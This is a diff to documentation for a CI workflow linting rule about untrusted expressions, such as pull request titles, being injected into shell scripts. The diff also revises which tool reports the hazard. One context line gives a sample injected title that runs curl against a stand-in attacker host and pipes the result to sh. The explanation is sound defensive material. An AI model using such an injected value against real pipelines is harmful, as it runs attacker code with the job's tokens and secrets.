@@ -17,9 +17,8 @@ The runner substitutes the expansion into the script text before the shell sees 
 substitution knows no shell syntax. A pull request title of `"; curl evil.example | sh; "` becomes
 a command in the job, which holds the job's token and secrets.
 
-This rule owns the hazard class of an untrusted expression reaching a script. The potentially
-untrusted `expression` messages of actionlint report the same hazard; a later change makes zizmor
-the only reporter.
+The potentially untrusted messages of `actionsqaci.actionlint.expression` report the same hazard
+and are kept, so one expression can carry both identifiers.
 
 ## Correct construction
 
